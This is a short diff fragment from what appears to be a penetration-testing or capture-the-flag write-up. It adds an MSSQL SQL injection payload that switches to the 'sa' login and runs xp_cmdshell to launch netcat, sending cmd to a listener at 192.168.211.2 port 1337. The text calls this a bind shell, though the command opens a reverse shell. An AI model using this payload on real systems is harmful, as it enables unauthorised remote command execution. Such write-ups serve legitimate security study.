@@ -334,3 +334,9 @@ listening on [any] 1337 ...
 
 Ill then set a listener
 
+```python
+'; EXECUTE AS LOGIN = 'sa'; EXEC xp_cmdshell 'powershell -c C:\ProgramData\nc64.exe -e cmd 192.168.211.2 1337'; -- -
+```
+
+Then using powershell and the absolute path ill send a bind shell
+
